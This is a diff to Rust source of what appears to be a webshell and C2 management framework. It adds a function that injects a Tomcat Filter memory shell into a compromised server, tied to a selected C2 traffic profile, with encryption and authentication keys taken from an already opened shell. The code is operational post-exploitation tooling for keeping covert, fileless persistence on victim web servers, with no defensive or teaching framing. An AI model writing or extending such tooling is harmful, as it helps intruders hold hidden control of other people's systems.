@@ -211,6 +211,71 @@ pub(crate) async fn invoke_module(
     }
 }
 
+/// Inject a Tomcat Filter memory shell bound to the selected C2 traffic profile
+/// (or the shell's bound profile when `c2_profile` is empty). Request carrier, encryption
+/// chains and envelope follow the chosen profile; auth keys come from the opened shell.
+pub(crate) async fn memshell_inject_profile(
+    core: &BackendCore,
+    id: &str,
+    url_pattern: &str,
+    filter_name: &str,
+    c2_profile: &str,
+) -> BackendResult<Value> {
+    let actor = require_write(core)?;
+    let (profile, bound_c2) = core.shell_profile_and_c2(id)?;
+    let c2 = if c2_profile.trim().is_empty() {
+        bound_c2.ok_or_else(|| {
+            BackendError::Validation(
+                "当前目标未绑定流量模板(c2_profile)，请选择其他流量模板，或改用内置 JSON 内存马"
+                    .into(),
+            )
+        })?
+    } else {
+        core.c2_profile_by_name(c2_profile.trim())?
+    };
+    let spec =
+        ws_generator::profile_memshell_spec(&c2, &profile.auth.secret_key, &profile.auth.password)
+            .map_err(|e| BackendError::Validation(e.to_string()))?;
+    let session = core.session(id)?;
+    let args = json!({
+        "urlPattern": url_pattern,
+        "filterName": filter_name,
+        "spec": spec,
+    });
+    let params_json = json!({ "method": "injectProfile", "args": args }).to_string();
+    match session
+        .execute(Operation::ModuleInvoke {
+            module: "memshell".to_string(),
+            params_json,
+        })
+        .await
+    {
+        Ok(res) => {
+            core.audit(
+                &actor.username,
+                Some(id),
+                "shell.module",
+                None,
+                "ok",
+                Some("memshell.injectProfile"),
+            );
+            Ok(operation_result_to_value(res))
+        }
+        Err(e) => {
+            let msg = e.to_string();
+            core.audit(
+                &actor.username,
+                Some(id),
+                "shell.module",
+                None,
+                "error",
+                Some(&msg),
+            );
+            Err(e.into())
+        }
+    }
+}
+
 // ---------------------------------------------------------------------------
 // Interactive terminal sessions (`interactive_shell` runtime module)
 // ---------------------------------------------------------------------------
